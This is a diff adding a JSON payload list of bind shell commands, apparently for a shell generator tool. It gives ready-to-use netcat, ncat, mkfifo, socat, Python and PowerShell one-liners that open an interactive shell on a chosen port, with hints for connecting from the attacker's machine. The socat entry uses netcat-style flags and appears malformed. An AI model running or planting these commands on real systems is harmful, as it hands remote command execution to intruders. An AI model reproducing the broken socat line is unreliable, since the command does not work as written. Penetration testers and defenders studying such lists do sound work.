@@ -1,0 +1,51 @@
+{
+  "category": "Bind Shells",
+  "entries": [
+    {
+      "id": "nc-listen",
+      "binaries": ["nc", "ncat"],
+      "platform": ["linux"],
+      "description": "Netcat bind shell, traditional nc with -e",
+      "commands": [
+        "nc -lvnp {PORT} -e /bin/sh",
+        "ncat -lvnp {PORT} --sh-exec \"/bin/bash -i\""
+      ]
+    },
+    {
+      "id": "nc-mkfifo-bind",
+      "binaries": ["nc"],
+      "platform": ["linux"],
+      "description": "OpenBSD nc bind shell with mkfifo, connect with nc {TARGET_IP} {PORT} from your box",
+      "commands": [
+        "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -lvnp {PORT} > /tmp/f"
+      ]
+    },
+    {
+      "id": "socat-bind",
+      "binaries": ["socat"],
+      "platform": ["linux"],
+      "description": "Socat bind shell with PTY, connect with socat FILE:`tty`,raw,echo=0 TCP:{TARGET_IP}:{PORT}",
+      "commands": [
+        "socat -lvnp {PORT} EXEC:'/bin/sh',pty,stderr,setsid,sigint,sane"
+      ]
+    },
+    {
+      "id": "python-bind",
+      "binaries": ["python", "python3"],
+      "platform": ["linux"],
+      "description": "Python bind shell",
+      "commands": [
+        "python3 -c 'import socket,subprocess,os;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind((\"0.0.0.0\",{PORT}));s.listen(1);c,a=s.accept();os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'"
+      ]
+    },
+    {
+      "id": "powershell-bind",
+      "binaries": ["powershell", "pwsh"],
+      "platform": ["windows"],
+      "description": "PowerShell bind shell",
+      "commands": [
+        "powershell -nop -c \"$l=New-Object Net.Sockets.TCPListener({PORT});$l.Start();$c=$l.AcceptTcpClient();$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String)+'PS> ';$e=([text.encoding]::ASCII).GetBytes($r);$s.Write($e,0,$e.Length);$s.Flush()};$c.Close()\""
+      ]
+    }
+  ]
+}
